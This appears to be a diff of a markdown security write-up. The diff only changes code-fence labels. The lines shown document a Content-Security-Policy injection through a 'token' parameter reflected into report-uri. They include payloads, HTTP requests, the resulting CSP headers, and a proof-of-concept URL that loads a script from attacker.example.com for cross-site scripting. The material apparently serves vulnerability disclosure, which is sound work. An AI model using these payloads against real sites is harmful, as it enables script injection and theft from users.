@@ -22,7 +22,7 @@ curl -sI "https://target.example.com/page?param=CANARY" | grep -i content-securi
 
 **Payload:**
 
-```
+```text
 token=SOMETOKEN;_
 ```
 
@@ -36,7 +36,7 @@ GET /page?token=SOMETOKEN;_ HTTP/1.1
 Host: target.example.com
 ```
 
-```
+```text
 Content-Security-Policy: ... script-src https://*.target.example.com 'unsafe-inline' 'unsafe-eval'; report-uri /api/log/csp?token=SOMETOKEN;_
 ```
 
@@ -46,7 +46,7 @@ Effect: No effective CSP.
 
 **Payload:**
 
-```
+```text
 token=SOMETOKEN;script-src-elem *
 ```
 
@@ -58,13 +58,13 @@ GET /page?token=SOMETOKEN;script-src-elem%20* HTTP/1.1
 Host: target.example.com
 ```
 
-```
+```text
 Content-Security-Policy: ... report-uri /api/log/csp?token=SOMETOKEN;script-src-elem *
 ```
 
 **PoC URL:**
 
-```
+```text
 https://target.example.com/page?token=SOMETOKEN;script-src-elem+*&content=<script+src="https://attacker.example.com/xss.js"></script>
 ```
 
